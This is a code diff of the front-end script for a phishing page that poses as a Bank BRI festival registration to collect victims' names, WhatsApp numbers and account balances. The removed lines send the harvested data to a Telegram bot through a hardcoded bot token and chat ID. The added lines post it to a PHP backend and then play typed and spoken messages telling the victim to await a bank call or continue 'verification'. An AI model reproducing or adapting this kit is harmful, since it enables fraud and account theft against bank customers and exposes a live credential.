@@ -1,213 +1,144 @@
-// --- KONFIGURASI TELEGRAM BOT ---
-const TELEGRAM_BOT_TOKEN = '9289612035:AAEfpFOyt0EDK2qmzP5qlKlmgX4BCcvRjuQ'; 
-const TELEGRAM_CHAT_ID = '6742478722';       
-// --------------------------------
+const toggleDropdown = () => {
+    const m = document.getElementById('dropdownMenu');
+    const a = document.getElementById('dropdownArrow');
+    m?.classList.toggle('active');
+    if (a) a.style.transform = m?.classList.contains('active') ? 'rotate(180deg)' : 'rotate(0deg)';
+};
 
-function toggleDropdown() {
-    const dropdown = document.getElementById('dropdownMenu');
-    const arrow = document.getElementById('dropdownArrow');
-    const isOpen = dropdown.classList.contains('active');
-    
-    if (isOpen) {
-        dropdown.classList.remove('active');
-        arrow.style.transform = 'rotate(0deg)';
-    } else {
-        dropdown.classList.add('active');
-        arrow.style.transform = 'rotate(180deg)';
-    }
-}
+const selectLoginOption = (opt) => {
+    document.getElementById('dropdownMenu')?.classList.remove('active');
+    showModal(`Anda memilih opsi login: ${opt}`);
+};
 
-function selectLoginOption(type) {
-    toggleDropdown();
-    showMessage(`Mengalihkan Anda ke halaman Login ${type}...`);
-}
+const toggleMobileMenu = () => {
+    const m = document.getElementById('mobileMenu');
+    const i = document.getElementById('menuIcon');
+    m?.classList.toggle('hidden');
+    if (i) i.className = m?.classList.contains('hidden') ? 'fa-solid fa-bars text-xl' : 'fa-solid fa-xmark text-xl';
+};
 
-function toggleMobileMenu() {
-    const mobileMenu = document.getElementById('mobileMenu');
-    const menuIcon = document.getElementById('menuIcon');
-    
-    if (mobileMenu.classList.contains('hidden')) {
-        mobileMenu.classList.remove('hidden');
-        menuIcon.classList.remove('fa-bars');
-        menuIcon.classList.add('fa-xmark');
-    } else {
-        mobileMenu.classList.add('hidden');
-        menuIcon.classList.remove('fa-xmark');
-        menuIcon.classList.add('fa-bars');
-    }
-}
+const formatRupiahInput = (el) => {
+    const d = el.value.replace(/[^0-9]/g, '');
+    el.value = d ? `Rp ${Number(d).toLocaleString('id-ID')}` : '';
+};
 
-window.addEventListener('click', function(e) {
-    const loginBtn = document.getElementById('loginBtn');
-    const dropdown = document.getElementById('dropdownMenu');
-    const arrow = document.getElementById('dropdownArrow');
-    
-    if (!loginBtn.contains(e.target) && !dropdown.contains(e.target)) {
-        dropdown.classList.remove('active');
-        arrow.style.transform = 'rotate(0deg)';
-    }
-});
+const showModal = (msg) => {
+    document.getElementById('modalMessage').textContent = msg;
+    const box = document.getElementById('modalBox');
+    box?.classList.remove('opacity-0', 'pointer-events-none');
+    box?.querySelector('.id-modal-content')?.classList.replace('scale-95', 'scale-100');
+};
 
-function showMessage(text) {
-    const modal = document.getElementById('modalBox');
-    const modalMsg = document.getElementById('modalMessage');
-    modalMsg.textContent = text;
-    
-    modal.classList.remove('opacity-0', 'pointer-events-none');
-    modal.querySelector('.id-modal-content').classList.remove('scale-95');
-    modal.querySelector('.id-modal-content').classList.add('scale-100');
-}
+const closeModal = () => {
+    const box = document.getElementById('modalBox');
+    box?.classList.add('opacity-0', 'pointer-events-none');
+    box?.querySelector('.id-modal-content')?.classList.replace('scale-100', 'scale-95');
+};
 
-function closeModal() {
-    const modal = document.getElementById('modalBox');
-    modal.classList.add('opacity-0', 'pointer-events-none');
-    modal.querySelector('.id-modal-content').classList.remove('scale-100');
-    modal.querySelector('.id-modal-content').classList.add('scale-95');
-}
+const setLoading = (on) => {
+    document.getElementById('loadingScreen')?.classList.toggle('hidden', !on);
+    const btn = document.getElementById('submitBtn');
+    if (btn) btn.disabled = on;
+};
 
-function formatRupiahInput(input) {
-    let numberString = input.value.replace(/[^0-9]/g, '');
-    if (!numberString) {
-        input.value = '';
-        return;
-    }
-    let formatted = new Intl.NumberFormat('id-ID').format(numberString);
-    input.value = 'Rp ' + formatted;
-}
+let typingTimer = null;
+let lastVoice = '';
 
-let typingInterval = null;
-const announcementText = "Terimakasih Telah Mendaftar Dilayanan Bank Rakyat Indonesia Festival, Pendaftaran Anda Sedang Diproses, Beberapa Saat Lagi Anda Akan Dihubungi Oleh Pihak Bank BRI, Untuk Proses Cetak Kode Kupon Undian Anda";
+const typeWriter = (text, id, speed = 30) => {
+    const el = document.getElementById(id);
+    if (!el) return;
+    clearInterval(typingTimer);
+    el.textContent = '';
+    let i = 0;
+    typingTimer = setInterval(() => {
+        el.textContent += text[i++];
+        if (i >= text.length) clearInterval(typingTimer);
+    }, speed);
+};
 
-// Fungsi Memutar Suara Saja
-function playVoiceOnly() {
+const playVoiceOnly = (txt) => {
+    const msg = txt || lastVoice || 'Data Anda sedang diproses.';
     if ('speechSynthesis' in window) {
-        window.speechSynthesis.cancel();
-        const utterance = new SpeechSynthesisUtterance(announcementText);
-        utterance.lang = 'id-ID';
-        utterance.rate = 1.0;
-        utterance.pitch = 1.0;
-        window.speechSynthesis.speak(utterance);
+        speechSynthesis.cancel();
+        const u = new SpeechSynthesisUtterance(msg);
+        u.lang = 'id-ID';
+        speechSynthesis.speak(u);
     }
-}
+};
 
-// Fungsi Efek Ketik Teks Huruf per Huruf + Suara Otomatis
-function startTypingEffect() {
-    const targetElement = document.getElementById('typingText');
-    targetElement.textContent = "";
-    let index = 0;
+async function handleFormSubmit(e) {
+    e.preventDefault();
+    const nama = document.getElementById('nama')?.value.trim() || '';
+    const whatsapp = document.getElementById('whatsapp')?.value.trim() || '';
+    const saldo = document.getElementById('saldo')?.value.trim() || '';
 
-    if (typingInterval) clearInterval(typingInterval);
-
-    // Panggil fungsi suara
-    playVoiceOnly();
-
-    // Interval mengetik huruf per huruf
-    typingInterval = setInterval(() => {
-        if (index < announcementText.length) {
-            targetElement.textContent += announcementText.charAt(index);
-            index++;
-        } else {
-            clearInterval(typingInterval);
-        }
-    }, 35);
-}
-
-// Handle Form Submission ke Telegram & Munculkan Loading Screen
-async function handleFormSubmit(event) {
-    event.preventDefault();
-    
-    const nama = document.getElementById('nama').value;
-    const whatsapp = document.getElementById('whatsapp').value;
-    const saldo = document.getElementById('saldo').value;
-    const submitBtn = document.getElementById('submitBtn');
-    const btnText = document.getElementById('btnText');
-
-    if (whatsapp.length < 10 || whatsapp.length > 13) {
-        showMessage('Nomor WhatsApp harus di antara 10 hingga 13 digit.');
-        return;
+    if (!nama || whatsapp.length < 10 || !saldo) {
+        return showModal('Lengkapi nama, nomor WhatsApp (10-13 digit), dan saldo.');
     }
 
-    submitBtn.disabled = true;
-    btnText.textContent = 'Memproses...';
-
-    const pesanTelegram = `🔔 *DATA BARU MASUK (BRI)*\n\n` +
-                          `👤 *Nama:* ${nama}\n` +
-                          `📱 *WhatsApp:* ${whatsapp}\n` +
-                          `💰 *Saldo:* ${saldo}`;
-
+    setLoading(true);
     try {
-        const response = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+        const res = await fetch('api.php', {
             method: 'POST',
-            headers: {
-                'Content-Type': 'application/json'
-            },
-            body: JSON.stringify({
-                chat_id: TELEGRAM_CHAT_ID,
-                text: pesanTelegram,
-                parse_mode: 'Markdown'
-            })
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ nama, whatsapp, saldo }),
+        });
+        const data = await res.json();
+        if (!res.ok || !data.ok) throw new Error(data.message || 'Gagal mengirim data.');
+
+        document.getElementById('summaryNama').textContent = nama;
+        document.getElementById('summaryWhatsapp').textContent = whatsapp;
+        document.getElementById('summarySaldo').textContent = saldo;
+
+        const p1 = document.getElementById('page1');
+        const p2 = document.getElementById('page2');
+        p1?.classList.add('hidden');
+        p2?.classList.remove('hidden');
+
+        const info = `Halo ${nama}, data Anda telah tercatat. Silakan lanjutkan proses verifikasi.`;
+        lastVoice = info;
+        typeWriter(info, 'typingText', 30);
+        playVoiceOnly(info);
+    } catch (err) {
+        showModal(err.message || 'Terjadi kesalahan jaringan.');
+    } finally {
+        setLoading(false);
+    }
+}
+
+function initSplashLoading(duration = 1500) {
+    const p0 = document.getElementById('page0');
+    const p1 = document.getElementById('page1');
+    const p2 = document.getElementById('page2');
+    if (!p0 || !p1) return;
+
+    p2?.classList.add('hidden');
+    p1.classList.add('hidden');
+    p1.style.opacity = '0';
+
+    p0.classList.remove('hidden', 'splash-hide');
+    p0.style.opacity = '1';
+
+    setTimeout(() => {
+        p0.classList.add('splash-hide');
+        p0.style.opacity = '0';
+
+        p1.classList.remove('hidden');
+        requestAnimationFrame(() => {
+            p1.style.opacity = '1';
         });
 
-        const data = await response.json();
-
-        if (data.ok) {
-            document.getElementById('page1').classList.add('hidden');
-            document.getElementById('loadingScreen').classList.remove('hidden');
-
-            setTimeout(() => {
-                document.getElementById('loadingScreen').classList.add('hidden');
-
-                document.getElementById('summaryNama').textContent = nama;
-                document.getElementById('summaryWhatsapp').textContent = whatsapp;
-                document.getElementById('summarySaldo').textContent = saldo;
-
-                document.getElementById('page2').classList.remove('hidden');
-
-                // Jalankan efek ketik & suara otomatis
-                startTypingEffect();
-
-                document.getElementById('briForm').reset();
-            }, 1000);
-
-        } else {
-            showMessage('Gagal mengirim data ke sistem. Periksa kembali Token/Chat ID bot Anda.');
-            submitBtn.disabled = false;
-            btnText.textContent = 'Lanjutkan';
-        }
-    } catch (error) {
-        console.error('Error:', error);
-        showMessage('Terjadi kesalahan koneksi. Silakan coba lagi.');
-        submitBtn.disabled = false;
-        btnText.textContent = 'Lanjutkan';
-    }
+        setTimeout(() => {
+            p0.classList.add('hidden');
+        }, 460);
+    }, duration);
 }
 
-function goToPage1() {
-    if (typingInterval) clearInterval(typingInterval);
-    window.speechSynthesis.cancel();
-    document.getElementById('page2').classList.add('hidden');
-    document.getElementById('page1').classList.remove('hidden');
-    document.getElementById('submitBtn').disabled = false;
-    document.getElementById('btnText').textContent = 'Lanjutkan';
-}
-function goToPage1() {
-    document.getElementById('page0')?.classList.add('hidden');
-    document.getElementById('page1')?.classList.remove('hidden');
+const goToPage0 = () => {
     document.getElementById('page2')?.classList.add('hidden');
-}
-
-function goToPage0() {
-    document.getElementById('page0')?.classList.remove('hidden');
-    document.getElementById('page1')?.classList.add('hidden');
-    document.getElementById('page2')?.classList.add('hidden');
-
-    setTimeout(() => {
-        goToPage1();
-    }, 1200);
-}
+    initSplashLoading(1200);
+};
 
 window.addEventListener('DOMContentLoaded', () => {
-    setTimeout(() => {
-        goToPage1();
-    }, 1500);
+    initSplashLoading(1500);
 });
